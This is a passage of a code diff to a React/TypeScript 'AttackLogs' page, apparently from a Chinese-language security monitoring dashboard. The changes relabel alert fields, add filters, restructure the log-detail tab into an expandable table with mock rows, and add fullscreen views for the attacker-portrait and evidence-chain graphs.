-                    return (levelOrder[a.threatLevel as keyof typeof levelOrder] || 0) - (levelOrder[b.threatLevel as keyof typeof levelOrder] || 0);
+                    const levelOrder: { [key: string]: number } = { '高危': 3, '中危': 2, '低危': 1 };
+                    return (levelOrder[a.threatLevel] || 0) - (levelOrder[b.threatLevel] || 0);
                 },
                 render: (text: string) => {
-                    const colors = {
-                        '高危': 'red',
-                        '中危': 'orange',
-                        '低危': 'green',
-                    };
-                    return <Tag color={colors[text as keyof typeof colors]} bordered={false}>{text}</Tag>;
+                    const config = levelConfig[text as keyof typeof levelConfig] || levelConfig['低危'];
+                    return (
+                        <div style={{ display: 'flex', alignItems: 'center', gap: '4px' }}>
+                            <RiAedFill size={24} color={config.color} />
+                            <span style={{ color: config.color }}>{config.label}</span>
+                        </div>
+                    );
                 },
             },
             {
@@ -1437,7 +1599,7 @@ const AttackLogs: React.FC = () => {
                 )
             },
             {
-                title: '告警分级',
+                title: '告警分类',
                 dataIndex: 'alertLevel',
                 width: 100,
                 render: (text: string) => (
@@ -1594,7 +1756,7 @@ const AttackLogs: React.FC = () => {
         }, [isVisible, inputRef]);
 
         const handleClickOutside = (e: MouseEvent) => {
-            if (inputRef && !inputRef.contains(e.target as Node)) {
+            if (inputRef && e.target instanceof Node && !inputRef.contains(e.target)) {
                 setIsVisible(false);
             }
         };
@@ -1756,9 +1918,9 @@ const AttackLogs: React.FC = () => {
                 <Col span={4}>
                     <Form.Item name="threatLevel" style={{ marginBottom: 0 }}>
                         <LabelSelect
-                            label="威胁等级"
+                            label="告警分级"
                             allowClear
-                            placeholder="请选择威胁等级"
+                            placeholder="请选择告警分级"
                             options={FILTER_OPTIONS.threatLevel.map(item => ({ label: item, value: item }))}
                         />
                     </Form.Item>
@@ -1822,6 +1984,16 @@ const AttackLogs: React.FC = () => {
                             allowClear
                             placeholder="请选择处理动作"
                             options={FILTER_OPTIONS.action.map(item => ({ label: item, value: item }))}
+                        />
+                    </Form.Item>
+                </Col>
+                <Col span={4}>
+                    <Form.Item name="alertLevel" style={{ marginBottom: 0 }}>
+                        <LabelSelect
+                            label="告警分类"
+                            allowClear
+                            placeholder="请选择告警分类"
+                            options={FILTER_OPTIONS.alertLevel.map(item => ({ label: item, value: item }))}
                         />
                     </Form.Item>
                 </Col>
@@ -2034,7 +2206,7 @@ const AttackLogs: React.FC = () => {
             <Drawer
                 title={
                     <div style={{ display: 'flex', alignItems: 'center', justifyContent: 'space-between' }}>
-                        <Typography.Title level={4} style={{ margin: 0, fontSize: '18px' }}>攻击日志详情</Typography.Title>
+                        <Typography.Title level={4} style={{ margin: 0, fontSize: '18px' }}>攻击告警</Typography.Title>
                     </div>
                 }
                 placement="right"
@@ -2042,26 +2214,25 @@ const AttackLogs: React.FC = () => {
                 onClose={() => setSelectedLog(null)}
                 open={!!selectedLog}
             >
-                <Card title="告警信息详情" style={{ marginBottom: 16 }} styles={{ body: { padding: '24px 6px' } }}>
+                <Card title="告警概览" style={{ marginBottom: 16 }} styles={{ body: { padding: '24px 6px' } }}>
                     <AttackPathVisualization
                         attackerInfo={{
                             ip: selectedLog?.attackIp || '',
-                            time: selectedLog?.lastAttackTime || '',
                             location: selectedLog?.location || '',
+                            firstAttackTime: selectedLog?.firstAttackTime,
                         }}
                         deviceInfo={{
                             intelType: selectedLog?.intelType || '',
-                            rule: selectedLog?.rule || '未知规则',
                             intelSource: selectedLog?.intelSource || '',
+                            lastAttackTime: selectedLog?.lastAttackTime,
                         }}
                         victimInfo={{
                             ip: selectedLog?.targetIp || '',
-                            port: selectedLog?.targetPort || '',
                             assetGroup: selectedLog?.assetGroup || '默认资产组',
                         }}
-                        attackStatus={selectedLog?.attackStatus}
                         threatLevel={selectedLog?.threatLevel || ''}
                         action={selectedLog?.action || ''}
+                        alertLevel={selectedLog?.alertLevel || '线索'}
                         onAddToBlacklist={(ip) => {
                             setSelectedLog({ ...selectedLog, attackIp: ip });
                             setListType('black');
@@ -2100,8 +2271,10 @@ const AttackLogs: React.FC = () => {
                             )}
                         </div>
 
+                        <div style={{ marginTop: 14, marginBottom: 8 }}>
+                            <span style={{ color: 'rgba(0, 0, 0, 0.45)', fontSize: '14px' }}>告警分析：</span>
+                        </div>
                         <div style={{
-                            marginTop: 14,
                             padding: '12px 16px',
                             background: '#fafafa',
                             borderRadius: '4px'
@@ -2117,6 +2290,7 @@ const AttackLogs: React.FC = () => {
                 </Card>
 
                 <Tabs
+                    destroyInactiveTabPane
                     items={[
                         {
                             key: 'attackerPortrait',
@@ -2149,7 +2323,11 @@ const AttackLogs: React.FC = () => {
                                                     nodesDraggable={false}
                                                     nodesConnectable={false}
                                                 >
-                                                    <Controls showZoom={true} showFitView={true} showInteractive={false} />
+                                                    <Controls showZoom={true} showFitView={true} showInteractive={false}>
+                                                        <ControlButton onClick={() => setFullscreenModal({ open: true, type: 'portrait' })}>
+                                                            <FullscreenOutlined />
+                                                        </ControlButton>
+                                                    </Controls>
                                                     <Background />
                                                 </ReactFlow>
                                             </div>
@@ -2164,283 +2342,281 @@ const AttackLogs: React.FC = () => {
                             children: (() => {
                                 const { nodes, edges } = getFlowData();
                                 return (
-                                    <div style={{ height: '400px', width: '100%', position: 'relative' }} className="attack-portrait-flow">
-                                        <ReactFlow
-                                            nodes={nodes}
-                                            edges={edges}
-                                            nodeTypes={nodeTypes}
-                                            fitView
-                                            minZoom={0.5}
-                                            maxZoom={1.5}
-                                            defaultEdgeOptions={{
-                                                type: 'smoothstep',
-                                                animated: true,
-                                                style: {
-                                                    stroke: '#b1b1b7',
-                                                    strokeWidth: 1,
-                                                    strokeDasharray: '5 5',
-                                                },
-                                                markerEnd: { type: MarkerType.ArrowClosed, color: '#b1b1b7' },
-                                            }}
-                                            proOptions={{ hideAttribution: true }}
-                                        >
-                                            <Background />
-                                            <Controls showInteractive={false} />
-                                        </ReactFlow>
-                                        <style>
-                                            {`
-                                            .react-flow__attribution {
-                                                display: none !important;
-                                            }
-                                        `}
-                                        </style>
-                                    </div>
+                                    <>
+                                        <div style={{ borderRadius: '6px' }}>
+                                            <style dangerouslySetInnerHTML={{ __html: attackPortraitStyles }} />
+                                            <div style={{ height: '400px', width: '100%' }} className="attack-portrait-flow">
+                                                <ReactFlow
+                                                    nodes={nodes}
+                                                    edges={edges}
+                                                    nodeTypes={nodeTypes}
+                                                    fitView
+                                                    fitViewOptions={{ padding: 0.2 }}
+                                                    zoomOnScroll={false}
+                                                    nodesDraggable={false}
+                                                    nodesConnectable={false}
+                                                    defaultEdgeOptions={{
+                                                        type: 'smoothstep',
+                                                        animated: true,
+                                                        style: {
+                                                            stroke: '#b1b1b7',
+                                                            strokeWidth: 1,
+                                                            strokeDasharray: '5 5',
+                                                        },
+                                                        markerEnd: { type: MarkerType.ArrowClosed, color: '#b1b1b7' },
+                                                    }}
+                                                >
+                                                    <Background />
+                                                    <Controls showZoom={true} showFitView={true} showInteractive={false} style={{ margin: '15px' }}>
+                                                        <ControlButton onClick={() => setFullscreenModal({ open: true, type: 'evidence' })}>
+                                                            <FullscreenOutlined />
+                                                        </ControlButton>
+                                                    </Controls>
+                                                </ReactFlow>
+                                            </div>
+                                        </div>
+                                    </>
                                 );
                             })(),
                         },
                         {
                             key: 'logDetail',
                             label: '日志详情',
-                            children: <Empty description="暂无数据" />,
-                        },
-                        {
-                            key: 'logInfo',
-                            label: '日志信息',
                             children: (
-                                <Space direction="vertical" style={{ width: '100%' }} size="large">
-                                    <Card title="请求地址">
-                                        <div style={{ display: 'flex', alignItems: 'center', gap: '8px', justifyContent: 'space-between', padding: '0 20px' }}>
-                                            <div style={{ display: 'flex', alignItems: 'center', gap: '8px' }}>
-                                                <Tag
-                                                    color={getProtocolColor(selectedLog?.requestInfo?.protocol || '')}
-                                                    bordered={false}
+                                <Table
+                                    dataSource={[
+                                        {
+                                            key: '1',
+                                            alertTime: selectedLog?.lastAttackTime || '2025-01-22 14:23:45',
+                                            targetPort: selectedLog?.targetPort || '8080',
+                                            attackResult: Math.random() > 0.5 ? '攻击成功' : '未知',
+                                            alertLevel: selectedLog?.alertLevel || '线索',
+                                        },
+                                        {
+                                            key: '2',
+                                            alertTime: dayjs(selectedLog?.lastAttackTime || new Date()).subtract(5, 'minute').format('YYYY-MM-DD HH:mm:ss'),
+                                            targetPort: selectedLog?.targetPort || '8080',
+                                            attackResult: Math.random() > 0.5 ? '攻击成功' : '未知',
+                                            alertLevel: selectedLog?.alertLevel || '线索',
+                                        },
+                                        {
+                                            key: '3',
+                                            alertTime: dayjs(selectedLog?.lastAttackTime || new Date()).subtract(12, 'minute').format('YYYY-MM-DD HH:mm:ss'),
+                                            targetPort: selectedLog?.targetPort || '8080',
+                                            attackResult: Math.random() > 0.5 ? '攻击成功' : '未知',
+                                            alertLevel: selectedLog?.alertLevel || '线索',
+                                        },
+                                    ]}
+                                    columns={[
+                                        {
+                                            title: '告警时间',
+                                            dataIndex: 'alertTime',
+                                            key: 'alertTime',
+                                            width: 200,
+                                            sorter: (a: any, b: any) => dayjs(a.alertTime).unix() - dayjs(b.alertTime).unix(),
+                                        },
+                                        {
+                                            title: '被攻击端口',
+                                            dataIndex: 'targetPort',
+                                            key: 'targetPort',
+                                            width: 120,
+                                        },
+                                        {
+                                            title: '告警分类',
+                                            dataIndex: 'alertLevel',
+                                            key: 'alertLevel',
+                                            width: 100,
+                                            render: (text: string) => (
+                                                <Tag color="geekblue" bordered={false}>{text}</Tag>
+                                            )
+                                        },
+                                        {
+                                            title: '攻击结果',
+                                            dataIndex: 'attackResult',
+                                            key: 'attackResult',
+                                            width: 120,
+                                            render: (text: string) => {
+                                                const color = text === '攻击成功' ? 'red' : 'default';
+                                                return <Tag color={color} bordered={false}>{text}</Tag>;
+                                            },
+                                        },
+                                        ...(selectedPermissions.includes('pacp_retention') ? [{
+                                            title: '操作',
+                                            key: 'action',
+                                            width: 120,
+                                            render: () => (
+                                                <Button
+                                                    type="link"
+                                                    onClick={() => message.info('正在准备下载PCAP包...')}
                                                 >
-                                                    {(selectedLog?.requestInfo?.protocol || 'unknown').toUpperCase()}
-                                                </Tag>
-                                                {!['dns', 'tcp', 'udp'].includes(selectedLog?.requestInfo?.protocol || '') && (
-                                                    <Tag color="green" bordered={false}>
-                                                        {selectedLog?.requestInfo?.method || 'GET'}
-                                                    </Tag>
-                                                )}
-                                                <Typography.Text copyable>
-                                                    {selectedLog?.requestInfo?.url || selectedLog?.requestInfo?.dnsName || selectedLog?.targetIp || ''}
-                                                </Typography.Text>
-                                                {!['dns', 'tcp', 'udp'].includes(selectedLog?.requestInfo?.protocol || '') && selectedLog?.responseInfo?.statusCode && (
-                                                    <Tag color="gold" bordered={false}>
-                                                        {selectedLog.responseInfo.statusCode}
-                                                    </Tag>
-                                                )}
-                                            </div>
-                                            {/* 下载PCAP包按钮 - 根据权限控制 */}
-                                            {selectedPermissions.includes('pacp_retention') && (
-                                                <Button type="link">下载PCAP包</Button>
-                                            )}
-                                        </div>
-                                    </Card>
+                                                    下载PCAP
+                                                </Button>
+                                            ),
+                                        }] : []),
+                                    ]}
+                                    expandable={{
+                                        expandedRowRender: (_record) => (
+                                            <div style={{ padding: '16px' }}>
+                                                <Space direction="vertical" style={{ width: '100%' }} size="large">
+                                                    <Card title="请求地址">
+                                                        <div style={{ display: 'flex', alignItems: 'center', gap: '8px', padding: '0 20px' }}>
+                                                            <Tag
+                                                                color={getProtocolColor(selectedLog?.requestInfo?.protocol || '')}
+                                                                bordered={false}
+                                                            >
+                                                                {(selectedLog?.requestInfo?.protocol || 'unknown').toUpperCase()}
+                                                            </Tag>
+                                                            <Tag color="green" bordered={false}>
+                                                                {selectedLog?.requestInfo?.method || 'GET'}
+                                                            </Tag>
+                                                            <Typography.Text copyable>
+                                                                {selectedLog?.requestInfo?.url || selectedLog?.targetIp || ''}
+                                                            </Typography.Text>
+                                                            {selectedLog?.responseInfo?.statusCode && (
+                                                                <Tag color="gold" bordered={false}>
+                                                                    {selectedLog.responseInfo.statusCode}
+                                                                </Tag>
+                                                            )}
+                                                        </div>
+                                                    </Card>
 
-                                    {(selectedLog?.dnsResponse || selectedLog?.requestInfo?.protocol === 'dns') && (
-                                        <Card title="DNS响应">
-                                            <div style={{ padding: '0 20px' }}>
-                                                <Tabs
-                                                    items={[
-                                                        {
-                                                            key: 'header',
-                                                            label: '报文头',
-                                                            children: (
-                                                                <Descriptions bordered column={2} size="small">
-                                                                    <Descriptions.Item label="报文标识">
-                                                                        {selectedLog?.dnsResponse?.header.id}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="响应标志">
-                                                                        {selectedLog?.dnsResponse?.header.qr ? '响应' : '查询'}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="操作码">
-                                                                        {selectedLog?.dnsResponse?.header.opcode}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="权威应答">
-                                                                        {selectedLog?.dnsResponse?.header.aa ? '是' : '否'}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="截断标志">
-                                                                        {selectedLog?.dnsResponse?.header.tc ? '是' : '否'}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="期望递归">
-                                                                        {selectedLog?.dnsResponse?.header.rd ? '是' : '否'}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="递归可用">
-                                                                        {selectedLog?.dnsResponse?.header.ra ? '是' : '否'}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="返回码">
-                                                                        {selectedLog?.dnsResponse?.header.rcode}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="问题数">
-                                                                        {selectedLog?.dnsResponse?.header.qdcount}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="回答数">
-                                                                        {selectedLog?.dnsResponse?.header.ancount}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="授权数">
-                                                                        {selectedLog?.dnsResponse?.header.nscount}
-                                                                    </Descriptions.Item>
-                                                                    <Descriptions.Item label="附加数">
-                                                                        {selectedLog?.dnsResponse?.header.arcount}
-                                                                    </Descriptions.Item>
-                                                                </Descriptions>
-                                                            ),
-                                                        },
-                                                        {
-                                                            key: 'answers',
-                                                            label: '应答记录',
-                                                            children: (
-                                                                <Table
-                                                                    dataSource={selectedLog?.dnsResponse?.answers.map((item: { name: string; type: string; ttl: number; data: string }, index: number) => ({ ...item, key: index }))}
-                                                                    columns={[
-                                                                        { title: '域名', dataIndex: 'name', key: 'name' },
-                                                                        { title: '记录类型', dataIndex: 'type', key: 'type' },
-                                                                        { title: 'TTL', dataIndex: 'ttl', key: 'ttl' },
-                                                                        { title: '记录值', dataIndex: 'data', key: 'data' },
+                                                    {selectedLog?.requestInfo && (
+                                                        <Card title="请求信息">
+                                                            <div style={{ padding: '0 20px' }}>
+                                                                <Tabs
+                                                                    items={[
+                                                                        {
+                                                                            key: 'headers',
+                                                                            label: '请求头',
+                                                                            children: (
+                                                                                <Table
+                                                                                    columns={[
+                                                                                        { title: '名称', dataIndex: 'name', key: 'name' },
+                                                                                        { title: '值', dataIndex: 'value', key: 'value' },
+                                                                                    ]}
+                                                                                    dataSource={Object.entries(selectedLog.requestInfo.headers).map(([key, value], index: number) => ({
+                                                                                        key: index,
+                                                                                        name: key,
+                                                                                        value: value
+                                                                                    }))}
+                                                                                    pagination={false}
+                                                                                    size="small"
+                                                                                />
+                                                                            ),
+                                                                        },
+                                                                        {
+                                                                            key: 'body',
+                                                                            label: '请求体',
+                                                                            children: (
+                                                                                <pre style={{ whiteSpace: 'pre-wrap', wordWrap: 'break-word' }}>
+                                                                                    {selectedLog.requestInfo.body ? JSON.stringify(selectedLog.requestInfo.body, null, 2) : ''}
+                                                                                </pre>
+                                                                            ),
+                                                                        },
+                                                                        {
+                                                                            key: 'params',
+                                                                            label: '请求参数',
+                                                                            children: <Empty description="暂无数据" />,
+                                                                        },
                                                                     ]}
-                                                                    pagination={false}
-                                                                    size="small"
                                                                 />
-                                                            ),
-                                                        },
-                                                        {
-                                                            key: 'authority',
-                                                            label: '权威记录',
-                                                            children: (
-                                                                <Table
-                                                                    dataSource={selectedLog?.dnsResponse?.authority.map((item: { name: string; type: string; ttl: number; data: string }, index: number) => ({ ...item, key: index }))}
-                                                                    columns={[
-                                                                        { title: '域名', dataIndex: 'name', key: 'name' },
-                                                                        { title: '记录类型', dataIndex: 'type', key: 'type' },
-                                                                        { title: 'TTL', dataIndex: 'ttl', key: 'ttl' },
-                                                                        { title: '记录值', dataIndex: 'data', key: 'data' },
-                                                                    ]}
-                                                                    pagination={false}
-                                                                    size="small"
-                                                                />
-                                                            ),
-                                                        },
-                                                        {
-                                                            key: 'additional',
-                                                            label: '附加记录',
-                                                            children: (
-                                                                <Table
-                                                                    dataSource={selectedLog?.dnsResponse?.additional.map((item: { name: string; type: string; ttl: number; data: string }, index: number) => ({ ...item, key: index }))}
-                                                                    columns={[
-                                                                        { title: '域名', dataIndex: 'name', key: 'name' },
-                                                                        { title: '记录类型', dataIndex: 'type', key: 'type' },
-                                                                        { title: 'TTL', dataIndex: 'ttl', key: 'ttl' },
-                                                                        { title: '记录值', dataIndex: 'data', key: 'data' },
-                                                                    ]}
-                                                                    pagination={false}
-                                                                    size="small"
-                                                                />
-                                                            ),
-                                                        },
-                                                    ]}
-                                                />
-                                            </div>
-                                        </Card>
-                                    )}
+                                                            </div>
+                                                        </Card>
+                                                    )}
 
-                                    {selectedLog?.requestInfo && (
-                                        <Card title="请求信息">
-                                            <div style={{ padding: '0 20px' }}>
-                                                <Tabs
-                                                    items={[
-                                                        {
-                                                            key: 'headers',
-                                                            label: '请求头',
-                                                            children: (
-                                                                <Table
-                                                                    columns={[
-                                                                        { title: '名称', dataIndex: 'name', key: 'name' },
-                                                                        { title: '值', dataIndex: 'value', key: 'value' },
+                                                    {selectedLog?.responseInfo && (
+                                                        <Card title="响应信息">
+                                                            <div style={{ padding: '0 20px' }}>
+                                                                <Tabs
+                                                                    items={[
+                                                                        {
+                                                                            key: 'headers',
+                                                                            label: '响应头',
+                                                                            children: (
+                                                                                <Table
+                                                                                    columns={[
+                                                                                        { title: '名称', dataIndex: 'name', key: 'name' },
+                                                                                        { title: '值', dataIndex: 'value', key: 'value' },
+                                                                                    ]}
+                                                                                    dataSource={Object.entries(selectedLog.responseInfo.headers).map(([key, value], index: number) => ({
+                                                                                        key: index,
+                                                                                        name: key,
+                                                                                        value: value
+                                                                                    }))}
+                                                                                    pagination={false}
+                                                                                    size="small"
+                                                                                />
+                                                                            ),
+                                                                        },
+                                                                        {
+                                                                            key: 'body',
+                                                                            label: '响应体',
+                                                                            children: (
+                                                                                <pre style={{ whiteSpace: 'pre-wrap', wordWrap: 'break-word' }}>
+                                                                                    {selectedLog.responseInfo.body ? JSON.stringify(selectedLog.responseInfo.body, null, 2) : ''}
+                                                                                </pre>
+                                                                            ),
+                                                                        },
                                                                     ]}
-                                                                    dataSource={Object.entries(selectedLog.requestInfo.headers).map(([key, value], index: number) => ({
-                                                                        key: index,
-                                                                        name: key,
-                                                                        value: value
-                                                                    }))}
-                                                                    pagination={false}
-                                                                    size="small"
                                                                 />
-                                                            ),
-                                                        },
-                                                        {
-                                                            key: 'body',
-                                                            label: '请求体',
-                                                            children: (
-                                                                <pre style={{ whiteSpace: 'pre-wrap', wordWrap: 'break-word' }}>
-                                                                    {selectedLog.requestInfo.body ? JSON.stringify(selectedLog.requestInfo.body, null, 2) : ''}
-                                                                </pre>
-                                                            ),
-                                                        },
-                                                        {
-                                                            key: 'params',
-                                                            label: '请求参数',
-                                                            children: <Empty description="暂无数据" />,
-                                                        },
-                                                    ]}
-                                                />
-                                            </div>
-                                        </Card>
-                                    )}
+                                                            </div>
+                                                        </Card>
+                                                    )}
 
-                                    {selectedLog?.responseInfo && (
-                                        <Card title="响应信息">
-                                            <div style={{ padding: '0 20px' }}>
-                                                <Tabs
-                                                    items={[
-                                                        {
-                                                            key: 'headers',
-                                                            label: '响应头',
-                                                            children: (
-                                                                <Table
-                                                                    columns={[
-                                                                        { title: '名称', dataIndex: 'name', key: 'name' },
-                                                                        { title: '值', dataIndex: 'value', key: 'value' },
-                                                                    ]}
-                                                                    dataSource={Object.entries(selectedLog.responseInfo.headers).map(([key, value], index: number) => ({
-                                                                        key: index,
-                                                                        name: key,
-                                                                        value: value
-                                                                    }))}
-                                                                    pagination={false}
-                                                                    size="small"
-                                                                />
-                                                            ),
-                                                        },
-                                                        {
-                                                            key: 'body',
-                                                            label: '响应体',
-                                                            children: (
-                                                                <pre style={{ whiteSpace: 'pre-wrap', wordWrap: 'break-word' }}>
-                                                                    {selectedLog.responseInfo.body ? JSON.stringify(selectedLog.responseInfo.body, null, 2) : ''}
-                                                                </pre>
-                                                            ),
-                                                        },
-                                                    ]}
-                                                />
+                                                    {selectedLog?.localVerification && (
+                                                        <Card title="二次本地校准">
+                                                            <div style={{ padding: '0 20px' }}>
+                                                                <div style={{ display: 'flex', flexDirection: 'column', gap: '16px' }}>
+                                                                    <div style={{ display: 'flex', alignItems: 'center', gap: '8px' }}>
+                                                                        <Typography.Text strong style={{ width: '80px' }}>威胁等级：</Typography.Text>
+                                                                        <Tag color={selectedLog.threatLevel === '高危' ? 'red' : (selectedLog.threatLevel === '中危' ? 'orange' : 'default')}>
+                                                                            {selectedLog.threatLevel}
+                                                                        </Tag>
+                                                                    </div>
+                                                                    <div style={{ display: 'flex', gap: '8px' }}>
+                                                                        <Typography.Text strong style={{ width: '80px', flexShrink: 0 }}>行为描述：</Typography.Text>
+                                                                        <Typography.Text>{selectedLog.localVerification.ruleName}</Typography.Text>
+                                                                    </div>
+                                                                    <div style={{ display: 'flex', gap: '8px' }}>
+                                                                        <Typography.Text strong style={{ width: '80px', flexShrink: 0 }}>攻击危害：</Typography.Text>
+                                                                        <Typography.Text>
+                                                                            {selectedLog.intelType}攻击可能导致系统安全风险，建议立即进行安全加固和漏洞修复。攻击者可能利用此漏洞获取敏感信息或控制系统权限。
+                                                                        </Typography.Text>
+                                                                    </div>
+                                                                    <div style={{ display: 'flex', gap: '8px' }}>
+                                                                        <Typography.Text strong style={{ width: '80px', flexShrink: 0 }}>Payload：</Typography.Text>
+                                                                        <div style={{ flex: 1, background: '#fafafa', padding: '12px', borderRadius: '4px' }}>
+                                                                            <Typography.Text code style={{ wordBreak: 'break-all', whiteSpace: 'pre-wrap' }}>
+                                                                                {(() => {
+                                                                                    const payload = selectedLog.requestInfo?.body?.payload || 'Base64编码的攻击载荷...';
+                                                                                    const highlight = selectedLog.requestInfo?.body?.highlight;
+                                                                                    if (!highlight) return payload;
+                                                                                    const parts = payload.split(highlight);
+                                                                                    if (parts.length === 1) return payload;
+                                                                                    return (
+                                                                                        <>
+                                                                                            {parts[0]}
+                                                                                            <span style={{ backgroundColor: '#fff566', color: '#000', padding: '0 2px' }}>
+                                                                                                {highlight}
+                                                                                            </span>
+                                                                                            {parts[1]}
+                                                                                        </>
+                                                                                    );
+                                                                                })()}
+                                                                            </Typography.Text>
+                                                                        </div>
+                                                                    </div>
+                                                                </div>
+                                                            </div>
+                                                        </Card>
+                                                    )}
+                                                </Space>
                                             </div>
-                                        </Card>
-                                    )}
-
-                                    {selectedLog?.localVerification && (
-                                        <Card title="二次本地校准">
-                                            <div style={{ padding: '0 20px' }}>
-                                                <Descriptions column={2}>
-                                                    <Descriptions.Item label="规则名称">{selectedLog.localVerification.ruleName}</Descriptions.Item>
-                                                    <Descriptions.Item label="规则号">{selectedLog.localVerification.protocolNumber}</Descriptions.Item>
-                                                    <Descriptions.Item label="协议类型">{selectedLog.localVerification.protocolType}</Descriptions.Item>
-                                                    <Descriptions.Item label="攻击类型">{selectedLog.localVerification.attackType}</Descriptions.Item>
-                                                    <Descriptions.Item label="攻击特征">{selectedLog.localVerification.attackFeatures}</Descriptions.Item>
-                                                </Descriptions>
-                                            </div>
-                                        </Card>
-                                    )}
-                                </Space>
+                                        ),
+                                        rowExpandable: () => true,
+                                    }}
+                                    pagination={false}
+                                />
                             ),
                         },
                         {
@@ -2488,6 +2664,100 @@ const AttackLogs: React.FC = () => {
                         </div>
                     </Space>
                 </Space>
+            </Modal>
+
+            {/* 全屏Modal */}
+            <Modal
+                title={
+                    <div style={{ display: 'flex', alignItems: 'center', justifyContent: 'space-between' }}>
+                        <Typography.Title level={4} style={{ margin: 0, fontSize: '18px' }}>
+                            {fullscreenModal.type === 'portrait' ? '攻击者画像' : '攻击证据链'}
+                        </Typography.Title>
+                        <Button
+                            type="text"
+                            icon={<FullscreenExitOutlined />}
+                            onClick={() => setFullscreenModal({ open: false, type: null })}
+                        >
+                            退出全屏
+                        </Button>
+                    </div>
+                }
+                open={fullscreenModal.open}
+                onCancel={() => setFullscreenModal({ open: false, type: null })}
+                closable={false}
+                footer={null}
+                width="95vw"
+                centered
+                styles={{
+                    body: {
+                        height: '85vh',
+                        padding: '20px',
+                    }
+                }}
+            >
+                {fullscreenModal.type === 'portrait' && (() => {
+                    const { attackNodes, attackEdges } = getAttackPortraitData();
+                    return (
+                        <div style={{ height: '100%', width: '100%' }}>
+                            <style dangerouslySetInnerHTML={{ __html: attackPortraitStyles }} />
+                            <div style={{ height: '100%', width: '100%' }} className="attack-portrait-flow">
+                                <ReactFlow
+                                    nodes={attackNodes}
+                                    edges={attackEdges}
+                                    nodeTypes={nodeTypes}
+                                    onNodeClick={(_event, node) => {
+                                        if (['target', 'method', 'industry', 'port'].includes(node.id)) {
+                                            handlePortraitNodeClick(node.id);
+                                        } else if (node.id.startsWith('method-') && !node.id.includes('-1-')) {
+                                            handlePortraitSubNodeClick(node.id);
+                                        }
+                                    }}
+                                    fitView
+                                    fitViewOptions={{ padding: 0.2 }}
+                                    zoomOnScroll={true}
+                                    nodesDraggable={true}
+                                    nodesConnectable={false}
+                                >
+                                    <Controls showZoom={true} showFitView={true} showInteractive={false} />
+                                    <Background />
+                                </ReactFlow>
+                            </div>
+                        </div>
+                    );
+                })()}
+                {fullscreenModal.type === 'evidence' && (() => {
+                    const { nodes, edges } = getFlowData();
+                    return (
+                        <div style={{ height: '100%', width: '100%' }}>
+                            <style dangerouslySetInnerHTML={{ __html: attackPortraitStyles }} />
+                            <div style={{ height: '100%', width: '100%' }} className="attack-portrait-flow">
+                                <ReactFlow
+                                    nodes={nodes}
+                                    edges={edges}
+                                    nodeTypes={nodeTypes}
+                                    fitView
+                                    fitViewOptions={{ padding: 0.2 }}
+                                    zoomOnScroll={true}
+                                    nodesDraggable={true}
+                                    nodesConnectable={false}
+                                    defaultEdgeOptions={{
+                                        type: 'smoothstep',
+                                        animated: true,
+                                        style: {
+                                            stroke: '#b1b1b7',
+                                            strokeWidth: 1,
+                                            strokeDasharray: '5 5',
+                                        },
+                                        markerEnd: { type: MarkerType.ArrowClosed, color: '#b1b1b7' },
+                                    }}
+                                >
+                                    <Background />
+                                    <Controls showZoom={true} showFitView={true} showInteractive={false} />
+                                </ReactFlow>
+                            </div>
+                        </div>
+                    );
+                })()}
             </Modal>
         </div>
     );
